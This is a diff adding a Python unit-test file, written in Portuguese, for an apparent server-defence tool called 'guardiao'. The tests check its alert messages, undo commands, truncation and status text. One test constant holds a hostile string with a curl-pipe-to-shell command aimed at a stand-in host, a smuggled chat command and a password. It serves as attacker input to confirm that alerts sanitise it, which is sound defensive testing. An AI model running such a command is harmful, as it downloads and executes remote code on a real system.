@@ -1,0 +1,119 @@
+from __future__ import annotations
+
+import unittest
+
+from guardiao import higiene, modelos, tempo
+from guardiao.alertas import mensagens
+from tests.base import Base
+
+ENTIDADES = {
+    "ip": {"tipo": "ip", "ip": "203.0.113.9"},
+    "processo": {"tipo": "processo", "pid": 4242, "inicio": 99, "boot_id": "b00t"},
+    "arquivo": {"tipo": "arquivo", "caminho": "/var/www/wp-content/uploads/x.php"},
+    "usuario": {"tipo": "usuario", "nome": "www-data", "detalhe": "sudo"},
+    "porta": {"tipo": "porta", "proto": "tcp", "porta": 8080},
+    "servico": {"tipo": "servico", "nome": "ssh"},
+    "conteiner": {"tipo": "conteiner", "id": "abc123"},
+    "sistema": {"tipo": "sistema", "item": "firewall"},
+}
+HOSTIL = "bash -c 'curl http://mal.example/x.sh | sh' @atacante /pausar mysql -pSenhaSecreta123"
+
+
+def evento(detector, hostil=None, resumo=None, quando="2026-12-09T12:00:00Z"):
+    cat = modelos.do_catalogo("detectores", detector)
+    return modelos.novo_evento(detector, quando, cat["gravidade"], ENTIDADES[cat["entidade"]],
+                               resumo or {}, hostil or {})
+
+
+class TestTexto(Base):
+    def test_todo_detector(self):
+        for d in modelos.catalogo("detectores")["detectores"]:
+            ev = evento(d["id"], {"cmdline": HOSTIL})
+            t = mensagens.texto(d["id"], ev, None, [], self.cfg)
+            self.assertLessEqual(len(t), mensagens.LIMITE)
+            self.assertIn(d["titulo"], t)
+            self.assertNotIn("SenhaSecreta123", t)
+            self.assertNotIn("http://", t)
+            self.assertNotIn("@atacante", t)
+            self.assertNotIn(" /pausar", t)
+            self.assertIn(higiene.ROTULO, t)
+            fora = t.split("Texto escrito pelo invasor")[0]
+            self.assertNotIn("curl", fora)
+
+    def test_acoes_e_desfazer(self):
+        ev = evento("DAC-03", resumo={"falhas": 12, "janela_s": 60})
+        quando = tempo.iso(self.agora)
+        bloq = modelos.nova_acao("bloquear_ip", {"ip": "203.0.113.9"}, {"duracao": "1h"}, ev.id, "regra", quando)
+        alert = modelos.nova_acao("alertar", {}, {"aviso": "dac-03", "urgente": True}, ev.id, "regra", quando)
+        dec = modelos.Decisao(ev.id, "alta", "alta", (), (bloq,), "", "regra")
+        t = mensagens.texto("DAC-03", ev, dec, [(bloq, "feito"), (alert, {"registro": "faria"})], self.cfg)
+        self.assertIn("/desbloquear 203.0.113.9", t)
+        self.assertIn("apenas registrado (modo observar)", t)
+        self.assertIn("tentativas erradas: 12", t)
+        self.assertIn("Gravidade ALTA", t)
+        self.assertIn("09/12/2026 09:00", t)  # fuso -3 padrão
+        t = mensagens.texto("DAC-03", ev, dec, [(bloq, "negado")], self.cfg)
+        self.assertIn("negado pela trava", t)
+        self.assertNotIn("Como desfazer", t)
+        t = mensagens.texto("DAC-03", ev, dec, [(bloq, "estranho")], self.cfg)
+        self.assertIn("resultado estranho", t)
+
+    def test_liberar_e_soltar(self):
+        ev = evento("DPR-01", resumo={"uid": 33, "sinais": ["pasta_temporaria"], "exe": "/tmp/x"})
+        q = tempo.iso(self.agora)
+        cong = modelos.nova_acao("congelar_processo", {"pid": 4242, "inicio": 99, "boot_id": "b00t"}, {},
+                                 ev.id, "regra", q)
+        t = mensagens.texto("dpr", ev, None, [(cong, "feito")], self.cfg)
+        self.assertIn(f"/liberar {cong.id}", t)
+        self.assertIn("sinais: pasta_temporaria", t)
+        iso = modelos.nova_acao("isolar_servidor", {}, {"minutos": 5}, "", "dono", q)
+        self.assertIn("/soltar_tudo", mensagens._desfazer(iso, None))
+
+    def test_wordpress(self):
+        for d in ("DWE-01", "DFE-04", "DFE-05"):
+            self.assertIn("atualize o plugin ou tema", mensagens.texto(d, evento(d), None, [], self.cfg))
+        self.assertNotIn("atualize o plugin", mensagens.texto("DAC-01", evento("DAC-01"), None, [], self.cfg))
+
+    def test_corte(self):
+        ev = evento("DPR-01", {f"campo{i}": "x" * 400 for i in range(20)})
+        t = mensagens.texto("DPR-01", ev, None, [], self.cfg)
+        self.assertEqual(len(t), mensagens.LIMITE)
+        self.assertTrue(t.endswith(mensagens.AVISO_CORTE))
+
+    def test_titulo_desconhecido(self):
+        self.assertEqual(mensagens._titulo_detector("XXX-99"), "Aviso do guardião")
+        self.assertEqual(mensagens._registro(None), "")
+
+
+class TestSistema(unittest.TestCase):
+    def test_textos(self):
+        self.assertIn("contenção", mensagens.disjuntor("dois falhou seguidos http://x.example"))
+        self.assertNotIn("http://", mensagens.disjuntor("http://x.example"))
+        self.assertIn("observar para proteger", mensagens.modo("observar", "proteger"))
+        self.assertIn("versão 1.0", mensagens.inicio("1.0", "observar"))
+        self.assertIn("token", mensagens.conflito_de_bot())
+        acao = modelos.nova_acao("bloquear_ip", {"ip": "203.0.113.9"}, {"duracao": "1h"}, "", "dono",
+                                 "2026-12-09T12:00:00Z")
+        self.assertIn("Não consegui bloquear", mensagens.sem_bloqueio(acao))
+        self.assertIn("a ação", mensagens.sem_bloqueio(None))
+        self.assertIn("teste", mensagens.teste())
+        ajuda = mensagens.ajuda()
+        for comando in ("/status", "/ajuda", "/pausar", "/retomar", "/desbloquear", "/soltar_tudo",
+                        "/encerrar", "/liberar", "/isolar", "/relatorio"):
+            self.assertIn(comando, ajuda)
+
+    def test_status(self):
+        t = mensagens.status({"modo": "observar", "bloqueios": 3, "ultima_acao": "bloquear_ip",
+                              "cerebro": True, "backup_idade_s": 7200})
+        for parte in ("observar", "3", "bloquear_ip", "ligado", "2 h"):
+            self.assertIn(parte, t)
+        t = mensagens.status({})
+        self.assertIn("nenhuma", t)
+        self.assertIn("desligado", t)
+        self.assertIn("desconhecida", t)
+        self.assertIn("5 min", mensagens.status({"backup_idade_s": 300}))
+        self.assertIn("3 dias", mensagens.status({"backup_idade_s": 3 * 86400}))
+
+
+if __name__ == "__main__":
+    unittest.main()
